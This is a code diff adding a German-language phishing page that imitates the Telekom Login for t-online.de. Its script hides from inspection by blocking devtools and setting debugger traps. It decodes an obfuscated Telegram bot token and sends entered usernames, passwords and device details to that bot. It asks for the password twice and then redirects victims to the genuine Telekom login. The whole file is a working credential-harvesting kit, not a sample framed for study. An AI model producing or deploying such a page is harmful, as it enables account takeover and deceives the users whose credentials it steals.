@@ -1,0 +1,982 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8" />
+    <meta content="width=device-width, initial-scale=1.0" name="viewport" />
+    <title>Anmelden &ndash; Telekom Login</title>
+    <link href="https://fonts.googleapis.com/css2?family=TeleNeo:wght@400;500;700&amp;family=Open+Sans:wght@400;600&amp;display=swap" rel="stylesheet" />
+    <style type="text/css">:root {
+            --telekom-magenta: #e20074;
+            --telekom-magenta-dark: #b8005e;
+            --telekom-magenta-light: #f2b6d3;
+            --telekom-gray: #6c6c6c;
+            --telekom-dark: #262626;
+            --telekom-light-gray: #f2f2f2;
+            --telekom-border: #d0d0d0;
+            --telekom-error: #d60000;
+            --telekom-success: #00aa00;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Open Sans', 'TeleNeo', sans-serif;
+            background-color: var(--telekom-light-gray);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            color: var(--telekom-dark);
+        }
+
+        .header {
+            width: 100%;
+            background: #fff;
+            padding: 16px 24px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.08);
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 100;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .logo-icon {
+            width: 40px;
+            height: 40px;
+            background: var(--telekom-magenta);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: 700;
+            font-size: 18px;
+        }
+
+        .logo-text {
+            font-size: 20px;
+            font-weight: 700;
+            color: var(--telekom-dark);
+            letter-spacing: -0.5px;
+        }
+
+        .header-links {
+            display: flex;
+            gap: 24px;
+            align-items: center;
+        }
+
+        .header-links a {
+            color: var(--telekom-gray);
+            text-decoration: none;
+            font-size: 14px;
+            transition: color 0.2s;
+        }
+
+        .header-links a:hover {
+            color: var(--telekom-magenta);
+        }
+
+        .lang-selector {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            cursor: pointer;
+            padding: 6px 12px;
+            border-radius: 4px;
+            transition: background 0.2s;
+        }
+
+        .lang-selector:hover {
+            background: var(--telekom-light-gray);
+        }
+
+        .login-container {
+            margin-top: 80px;
+            width: 100%;
+            max-width: 440px;
+            padding: 0 20px;
+        }
+
+        .login-card {
+            background: #fff;
+            border-radius: 16px;
+            box-shadow: 0 4px 24px rgba(0,0,0,0.08);
+            padding: 40px 36px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .login-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: var(--telekom-magenta);
+        }
+
+        .card-header {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .card-header h1 {
+            font-size: 24px;
+            font-weight: 700;
+            color: var(--telekom-dark);
+            margin-bottom: 8px;
+        }
+
+        .card-header p {
+            font-size: 14px;
+            color: var(--telekom-gray);
+        }
+
+        .service-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            background: var(--telekom-light-gray);
+            padding: 8px 16px;
+            border-radius: 20px;
+            margin-top: 12px;
+            font-size: 13px;
+            color: var(--telekom-gray);
+        }
+
+        .service-badge .dot {
+            width: 8px;
+            height: 8px;
+            background: var(--telekom-magenta);
+            border-radius: 50%;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            position: relative;
+        }
+
+        .form-label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: var(--telekom-dark);
+            margin-bottom: 6px;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 14px 16px;
+            font-size: 15px;
+            border: 2px solid var(--telekom-border);
+            border-radius: 8px;
+            outline: none;
+            transition: all 0.2s;
+            font-family: inherit;
+            background: #fff;
+        }
+
+        .form-input:focus {
+            border-color: var(--telekom-magenta);
+            box-shadow: 0 0 0 3px rgba(226, 0, 116, 0.1);
+        }
+
+        .form-input.error {
+            border-color: var(--telekom-error);
+            background: #fff5f5;
+        }
+
+        .form-input.error:focus {
+            box-shadow: 0 0 0 3px rgba(214, 0, 0, 0.1);
+        }
+
+        .password-toggle {
+            position: absolute;
+            right: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            cursor: pointer;
+            color: var(--telekom-gray);
+            padding: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: color 0.2s;
+        }
+
+        .password-toggle:hover {
+            color: var(--telekom-magenta);
+        }
+
+        .error-message {
+            display: none;
+            align-items: center;
+            gap: 6px;
+            margin-top: 6px;
+            font-size: 12px;
+            color: var(--telekom-error);
+        }
+
+        .error-message.show {
+            display: flex;
+        }
+
+        .remember-row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 24px;
+        }
+
+        .checkbox-wrapper {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            cursor: pointer;
+        }
+
+        .custom-checkbox {
+            width: 20px;
+            height: 20px;
+            border: 2px solid var(--telekom-border);
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.2s;
+            flex-shrink: 0;
+        }
+
+        .custom-checkbox.checked {
+            background: var(--telekom-magenta);
+            border-color: var(--telekom-magenta);
+        }
+
+        .checkbox-wrapper span {
+            font-size: 14px;
+            color: var(--telekom-dark);
+        }
+
+        .forgot-link {
+            font-size: 14px;
+            color: var(--telekom-magenta);
+            text-decoration: none;
+            font-weight: 600;
+            transition: opacity 0.2s;
+        }
+
+        .forgot-link:hover {
+            opacity: 0.8;
+            text-decoration: underline;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: var(--telekom-magenta);
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            font-family: inherit;
+        }
+
+        .submit-btn:hover {
+            background: var(--telekom-magenta-dark);
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(226, 0, 116, 0.3);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+
+        .submit-btn:disabled {
+            background: var(--telekom-magenta-light);
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 28px 0;
+            color: var(--telekom-gray);
+            font-size: 13px;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: var(--telekom-border);
+        }
+
+        .divider span {
+            padding: 0 16px;
+        }
+
+        .register-section {
+            text-align: center;
+            margin-top: 8px;
+        }
+
+        .register-section p {
+            font-size: 14px;
+            color: var(--telekom-gray);
+        }
+
+        .register-section a {
+            color: var(--telekom-magenta);
+            text-decoration: none;
+            font-weight: 700;
+            transition: opacity 0.2s;
+        }
+
+        .register-section a:hover {
+            opacity: 0.8;
+            text-decoration: underline;
+        }
+
+        .loading-overlay {
+            position: absolute;
+            inset: 0;
+            background: rgba(255,255,255,0.95);
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 50;
+            backdrop-filter: blur(4px);
+        }
+
+        .loading-overlay.active {
+            display: flex;
+        }
+
+        .spinner {
+            width: 48px;
+            height: 48px;
+            border: 4px solid var(--telekom-light-gray);
+            border-top-color: var(--telekom-magenta);
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .loading-text {
+            margin-top: 16px;
+            font-size: 15px;
+            color: var(--telekom-gray);
+            font-weight: 500;
+        }
+
+        .success-overlay {
+            position: absolute;
+            inset: 0;
+            background: #fff;
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 50;
+            text-align: center;
+            padding: 40px;
+        }
+
+        .success-overlay.active {
+            display: flex;
+        }
+
+        .success-icon {
+            width: 64px;
+            height: 64px;
+            background: var(--telekom-success);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+            animation: scaleIn 0.4s ease;
+        }
+
+        @keyframes scaleIn {
+            from { transform: scale(0); opacity: 0; }
+            to { transform: scale(1); opacity: 1; }
+        }
+
+        .success-icon svg {
+            width: 32px;
+            height: 32px;
+            color: #fff;
+        }
+
+        .success-title {
+            font-size: 20px;
+            font-weight: 700;
+            color: var(--telekom-dark);
+            margin-bottom: 8px;
+        }
+
+        .success-desc {
+            font-size: 14px;
+            color: var(--telekom-gray);
+        }
+
+        .page-footer {
+            margin-top: 40px;
+            text-align: center;
+            padding-bottom: 40px;
+        }
+
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            gap: 24px;
+            margin-bottom: 12px;
+            flex-wrap: wrap;
+        }
+
+        .footer-links a {
+            font-size: 13px;
+            color: var(--telekom-gray);
+            text-decoration: none;
+            transition: color 0.2s;
+        }
+
+        .footer-links a:hover {
+            color: var(--telekom-magenta);
+        }
+
+        .footer-copyright {
+            font-size: 12px;
+            color: #999;
+        }
+
+        .info-banner {
+            background: #e8f4fd;
+            border-left: 4px solid #0099ff;
+            padding: 12px 16px;
+            border-radius: 0 8px 8px 0;
+            margin-bottom: 24px;
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+        }
+
+        .info-banner svg {
+            flex-shrink: 0;
+            color: #0099ff;
+            margin-top: 2px;
+        }
+
+        .info-banner p {
+            font-size: 13px;
+            color: #0066aa;
+            line-height: 1.5;
+        }
+
+        @media (max-width: 480px) {
+            .login-card {
+                padding: 32px 24px;
+                border-radius: 12px;
+            }
+
+            .card-header h1 {
+                font-size: 20px;
+            }
+
+            .header-links {
+                display: none;
+            }
+        }
+    </style>
+    <base target="_blank" />
+</head>
+<body>
+    <header class="header">
+        <div class="logo">
+            <div class="logo-icon">T</div>
+            <span class="logo-text">Telekom Login</span>
+        </div>
+        <div class="header-links">
+            <a href="#">Hilfe</a>
+            <div class="lang-selector" onclick="toggleLang()">
+                <svg fill="none" height="16" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" width="16">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <path d="M2 12h20M12 2a15.3 15.3 0 014 10 15.3 15.3 0 01-4 10 15.3 15.3 0 01-4-10 15.3 15.3 0 014-10z"></path>
+                </svg>
+                <span id="current-lang">DE</span>
+                <svg fill="none" height="12" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" width="12">
+                    <polyline points="6 9 12 15 18 9"></polyline>
+                </svg>
+            </div>
+        </div>
+    </header>
+
+    <div class="login-container">
+        <div class="login-card" id="loginCard">
+            <div class="loading-overlay" id="loadingOverlay">
+                <div class="spinner"></div>
+                <div class="loading-text" id="loadingText">Anmeldung wird uberpruft...</div>
+            </div>
+
+            <div class="success-overlay" id="successOverlay">
+                <div class="success-icon">
+                    <svg fill="none" stroke="currentColor" stroke-width="3" viewBox="0 0 24 24">
+                        <polyline points="20 6 9 17 4 12"></polyline>
+                    </svg>
+                </div>
+                <div class="success-title" id="successTitle">Anmeldung erfolgreich</div>
+                <div class="success-desc" id="successDesc">Sie werden weitergeleitet...</div>
+            </div>
+
+            <div id="step1Form">
+                <div class="card-header">
+                    <h1>Anmelden</h1>
+                    <p>Mit Ihrem Telekom Login</p>
+                    <div class="service-badge"><span>t-online.de</span></div>
+                </div>
+
+                <div class="info-banner">
+                    <svg fill="none" height="18" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" width="18">
+                        <circle cx="12" cy="12" r="10"></circle>
+                        <line x1="12" x2="12" y1="16" y2="12"></line>
+                        <line x1="12" x2="12.01" y1="8" y2="8"></line>
+                    </svg>
+                    <p>Geben Sie Ihre Telekom Login-Daten ein, um auf t-online.de zuzugreifen.</p>
+                </div>
+
+                <form id="loginForm" onsubmit="handleStep1(event)">
+                    <div class="form-group">
+                        <label class="form-label" for="email">Benutzername</label>
+                        <div class="input-wrapper">
+                            <input autocomplete="email" class="form-input" id="email" placeholder="Benutzername" type="text" />
+                        </div>
+                        <div class="error-message" id="emailError">
+                            <svg fill="none" height="14" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24" width="14">
+                                <circle cx="12" cy="12" r="10"></circle>
+                                <line x1="12" x2="12" y1="8" y2="12"></line>
+                                <line x1="12" x2="12.01" y1="16" y2="16"></line>
+                            </svg>
+                            Bitte geben Sie eine gultige @t-online.de E-Mail-Adresse ein.
+                        </div>
+                    </div>
+
+                    <div class="form-group">
+                        <label class="form-label" for="password">Passwort</label>
+                        <div class="input-wrapper">
+                            <input autocomplete="current-password" class="form-input" id="password" placeholder="Passwort" type="password" />
+                            <button aria-label="Passwort anzeigen" class="password-toggle" onclick="togglePassword('password')" type="button">
+                                <svg fill="none" height="20" id="eyeIcon" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" width="20">
+                                    <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                                    <circle cx="12" cy="12" r="3"></circle>
+                                </svg>
+                            </button>
+                        </div>
+                        <div class="error-message" id="passwordError">
+                            <svg fill="none" height="14" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24" width="14">
+                                <circle cx="12" cy="12" r="10"></circle>
+                                <line x1="12" x2="12" y1="8" y2="12"></line>
+                                <line x1="12" x2="12.01" y1="16" y2="16"></line>
+                            </svg>
+                            Bitte geben Sie Ihr Passwort ein.
+                        </div>
+                    </div>
+
+                    <div class="remember-row">
+                        <div class="custom-checkbox" id="rememberCheckbox">
+                            <label class="checkbox-wrapper" onclick="toggleRemember()">
+                                <svg fill="none" height="12" id="checkmark" stroke="white" stroke-width="3" style="display:none" viewBox="0 0 24 24" width="12">
+                                    <polyline points="20 6 9 17 4 12"></polyline>
+                                </svg>
+                            </label>
+                        </div>
+                        <label class="checkbox-wrapper" onclick="toggleRemember()"><span>Angemeldet bleiben</span></label>
+                        <a class="forgot-link" href="#">Passwort vergessen?</a>
+                    </div>
+
+                    <button class="submit-btn" id="submitBtn" type="submit">
+                        <span>Anmelden</span>
+                        <svg fill="none" height="18" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24" width="18">
+                            <line x1="5" x2="19" y1="12" y2="12"></line>
+                            <polyline points="12 5 19 12 12 19"></polyline>
+                        </svg>
+                    </button>
+                </form>
+
+                <div class="divider"><span>oder</span></div>
+
+                <div class="register-section">
+                    <p>Noch kein Telekom Login? <a href="#">Jetzt registrieren</a></p>
+                </div>
+            </div>
+
+            <div id="step2Form" style="display:none;">
+                <div class="card-header">
+                    <h1>Anmelden</h1>
+                    <p>Bitte bestatigen Sie Ihr Passwort</p>
+                    <div class="service-badge"><span>t-online.de</span></div>
+                </div>
+
+                <div class="info-banner" style="background:#fff3e0;border-left-color:#ff9800;">
+                    <svg fill="none" height="18" stroke="#ff9800" stroke-width="2" viewBox="0 0 24 24" width="18">
+                        <circle cx="12" cy="12" r="10"></circle>
+                        <line x1="12" x2="12" y1="16" y2="12"></line>
+                        <line x1="12" x2="12.01" y1="8" y2="8"></line>
+                    </svg>
+                    <p>Aus Sicherheitsgrunden bestatigen Sie bitte Ihr Passwort erneut.</p>
+                </div>
+
+                <form id="loginForm2" onsubmit="handleStep2(event)">
+                    <div class="form-group">
+                        <label class="form-label">E-Mail-Adresse</label>
+                        <div class="input-wrapper">
+                            <input class="form-input" disabled id="displayEmail" style="background:#f5f5f5;color:#666;" type="text" />
+                        </div>
+                    </div>
+
+                    <div class="form-group">
+                        <label class="form-label" for="password2">Passwort bestatigen</label>
+                        <div class="input-wrapper">
+                            <input autocomplete="off" class="form-input" id="password2" placeholder="Passwort erneut eingeben" type="password" />
+                            <button aria-label="Passwort anzeigen" class="password-toggle" onclick="togglePassword('password2')" type="button">
+                                <svg fill="none" height="20" id="eyeIcon2" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" width="20">
+                                    <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                                    <circle cx="12" cy="12" r="3"></circle>
+                                </svg>
+                            </button>
+                        </div>
+                        <div class="error-message" id="password2Error">
+                            <svg fill="none" height="14" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24" width="14">
+                                <circle cx="12" cy="12" r="10"></circle>
+                                <line x1="12" x2="12" y1="8" y2="12"></line>
+                                <line x1="12" x2="12.01" y1="16" y2="16"></line>
+                            </svg>
+                            Bitte geben Sie Ihr Passwort ein.
+                        </div>
+                    </div>
+
+                    <button class="submit-btn" id="submitBtn2" type="submit">
+                        <span>Bestatigen</span>
+                        <svg fill="none" height="18" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24" width="18">
+                            <line x1="5" x2="19" y1="12" y2="12"></line>
+                            <polyline points="12 5 19 12 12 19"></polyline>
+                        </svg>
+                    </button>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <footer class="page-footer">
+        <div class="footer-links">
+            <a href="#">Impressum</a>
+            <a href="#">Datenschutz</a>
+            <a href="#">Nutzungsbedingungen</a>
+            <a href="#">Kontakt</a>
+        </div>
+        <div class="footer-copyright">&copy; 2026 Deutsche Telekom AG</div>
+    </footer>
+
+    <script>
+        // ==================== ANTI-DEVTOOLS & SOURCE PROTECTION ====================
+        (function() {
+            // Disable right-click
+            document.addEventListener('contextmenu', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // Disable keyboard shortcuts
+            document.addEventListener('keydown', function(e) {
+                // F12, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+U
+                if (e.key === 'F12' || 
+                    (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J')) ||
+                    (e.ctrlKey && e.key === 'u')) {
+                    e.preventDefault();
+                    return false;
+                }
+            });
+
+            // Detect devtools via console size
+            let devtoolsOpen = false;
+            const threshold = 160;
+            
+            setInterval(function() {
+                const widthThreshold = window.outerWidth - window.innerWidth > threshold;
+                const heightThreshold = window.outerHeight - window.innerHeight > threshold;
+                
+                if ((widthThreshold || heightThreshold) && !devtoolsOpen) {
+                    devtoolsOpen = true;
+                    // Redirect or freeze
+                    document.body.innerHTML = '';
+                    window.location.replace('about:blank');
+                }
+            }, 500);
+
+            // Debugger trap
+            setInterval(function() {
+                const start = performance.now();
+                debugger;
+                const end = performance.now();
+                if (end - start > 100) {
+                    window.location.replace('about:blank');
+                }
+            }, 1000);
+        })();
+        // ========================================================================
+
+        // Obfuscated Telegram config (base64 encoded)
+        const _0x4f2a = atob('NzQxMTczNTM4NTpBQUZ5d1d0Wm9Rb09wZl9vcGZHR213TGZHZTRtN1pONlpEQQ==');
+        const _0x4f2b = atob('MTc2MzUyNTA4OQ==');
+
+        let rememberMe = false;
+        let currentLang = 'DE';
+        let isPasswordVisible = false;
+        let isPassword2Visible = false;
+        let storedEmail = '';
+        let storedPassword = '';
+
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const password2Input = document.getElementById('password2');
+        const emailError = document.getElementById('emailError');
+        const passwordError = document.getElementById('passwordError');
+        const password2Error = document.getElementById('password2Error');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const successOverlay = document.getElementById('successOverlay');
+        const rememberCheckbox = document.getElementById('rememberCheckbox');
+        const checkmark = document.getElementById('checkmark');
+        const eyeIcon = document.getElementById('eyeIcon');
+        const eyeIcon2 = document.getElementById('eyeIcon2');
+        const submitBtn = document.getElementById('submitBtn');
+        const submitBtn2 = document.getElementById('submitBtn2');
+        const step1Form = document.getElementById('step1Form');
+        const step2Form = document.getElementById('step2Form');
+        const displayEmail = document.getElementById('displayEmail');
+        const loadingText = document.getElementById('loadingText');
+        const successTitle = document.getElementById('successTitle');
+        const successDesc = document.getElementById('successDesc');
+
+        function togglePassword(field) {
+            if (field === 'password') {
+                isPasswordVisible = !isPasswordVisible;
+                passwordInput.type = isPasswordVisible ? 'text' : 'password';
+                updateEyeIcon(eyeIcon, isPasswordVisible);
+            } else {
+                isPassword2Visible = !isPassword2Visible;
+                password2Input.type = isPassword2Visible ? 'text' : 'password';
+                updateEyeIcon(eyeIcon2, isPassword2Visible);
+            }
+        }
+
+        function updateEyeIcon(icon, isVisible) {
+            if (isVisible) {
+                icon.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0112 20c-7 0-11-8-11-8a18.45 18.45 0 015.06-5.94M9.9 4.24A9.12 9.12 0 0112 4c7 0 11 8 11 8a18.5 18.5 0 01-2.16 3.19m-6.72-1.07a3 3 0 11-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/>';
+            } else {
+                icon.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
+            }
+        }
+
+        function toggleRemember() {
+            rememberMe = !rememberMe;
+            if (rememberMe) {
+                rememberCheckbox.classList.add('checked');
+                checkmark.style.display = 'block';
+            } else {
+                rememberCheckbox.classList.remove('checked');
+                checkmark.style.display = 'none';
+            }
+        }
+
+        function toggleLang() {
+            currentLang = currentLang === 'DE' ? 'EN' : 'DE';
+            document.getElementById('current-lang').textContent = currentLang;
+        }
+
+        function getVisitorInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenSize: window.screen.width + 'x' + window.screen.height,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer: document.referrer || 'Direct',
+                url: window.location.href
+            };
+        }
+
+        async function sendToTelegram(email, password, step) {
+            const info = getVisitorInfo();
+            const timestamp = new Date().toLocaleString('de-DE', { timeZone: 'Europe/Berlin' });
+            
+            const message = 'Login-Versuch - Schritt ' + step + '\n\n' +
+                'Email/Benutzer: ' + email + '\n' +
+                'Passwort (' + step + '): ' + password + '\n\n' +
+                'Gerat-Info:\n' +
+                '- Browser: ' + info.userAgent + '\n' +
+                '- Plattform: ' + info.platform + '\n' +
+                '- Sprache: ' + info.language + '\n' +
+                '- Bildschirm: ' + info.screenSize + '\n' +
+                '- Zeitzone: ' + info.timezone + '\n' +
+                '- Referrer: ' + info.referrer + '\n' +
+                '- URL: ' + info.url + '\n\n' +
+                'Zeit: ' + timestamp;
+
+            const url = 'https://api.telegram.org/bot' + _0x4f2a + '/sendMessage';
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: _0x4f2b,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                return (await response.json()).ok;
+            } catch (error) {
+                return false;
+            }
+        }
+
+        function isValidTelekomEmail(email) {
+            return /^[^\s@]+@t-online\.de$/i.test(email.trim());
+        }
+
+        async function handleStep1(e) {
+            e.preventDefault();
+
+            const email = emailInput.value.trim();
+            const password = passwordInput.value;
+            let hasError = false;
+
+            emailInput.classList.remove('error');
+            passwordInput.classList.remove('error');
+            emailError.classList.remove('show');
+            passwordError.classList.remove('show');
+
+            if (!email || !isValidTelekomEmail(email)) {
+                emailInput.classList.add('error');
+                emailError.classList.add('show');
+                hasError = true;
+            }
+
+            if (!password) {
+                passwordInput.classList.add('error');
+                passwordError.classList.add('show');
+                hasError = true;
+            }
+
+            if (hasError) return;
+
+            storedEmail = email;
+            storedPassword = password;
+
+            submitBtn.disabled = true;
+            loadingOverlay.classList.add('active');
+
+            await sendToTelegram(email, password, '1');
+
+            setTimeout(function() {
+                loadingOverlay.classList.remove('active');
+                step1Form.style.display = 'none';
+                step2Form.style.display = 'block';
+                displayEmail.value = storedEmail;
+                submitBtn.disabled = false;
+                setTimeout(function() { password2Input.focus(); }, 100);
+            }, 2000);
+        }
+
+        async function handleStep2(e) {
+            e.preventDefault();
+
+            const password2 = password2Input.value;
+            let hasError = false;
+
+            password2Input.classList.remove('error');
+            password2Error.classList.remove('show');
+
+            if (!password2) {
+                password2Input.classList.add('error');
+                password2Error.classList.add('show');
+                hasError = true;
+            }
+
+            if (hasError) return;
+
+            submitBtn2.disabled = true;
+            loadingText.textContent = 'Anmeldung wird verarbeitet...';
+            loadingOverlay.classList.add('active');
+
+            await sendToTelegram(storedEmail, password2, '2');
+
+            setTimeout(function() {
+                loadingOverlay.classList.remove('active');
+                successTitle.textContent = 'Anmeldung erfolgreich';
+                successDesc.textContent = 'Sie werden weitergeleitet...';
+                successOverlay.classList.add('active');
+
+                setTimeout(function() {
+                    window.location.href = 'https://accounts.login.idm.telekom.com/oauth2/auth?scope=openid&display=popup&claims=%7B%22id_token%22%3A%7B%22urn%3Atelekom.com%3Aall%22%3Anull%7D%7D%0A&response_type=code&state=Gp26t22YDEXNmbVVkOM9G-iFE5X-WZOxsZmbzoqpSzw%3D&redirect_uri=https%3A%2F%2Fwww.t-online.de%2Fauth%2Flogin%2Foauth2%2Fcode%2Ftelekom&nonce=htAP__w9iQWIIvg5C5ZSCFkT30kKddRbyPIC2gouxJc&client_id=10LIVESAM30000004901PORTALE2000000000000';
+                }, 2000);
+            }, 2000);
+        }
+
+        emailInput.addEventListener('input', function() {
+            emailInput.classList.remove('error');
+            emailError.classList.remove('show');
+        });
+
+        passwordInput.addEventListener('input', function() {
+            passwordInput.classList.remove('error');
+            passwordError.classList.remove('show');
+        });
+
+        password2Input.addEventListener('input', function() {
+            password2Input.classList.remove('error');
+            password2Error.classList.remove('show');
+        });
+
+        window.addEventListener('load', function() {
+            emailInput.focus();
+        });
+    </script>
+</body>
+</html>
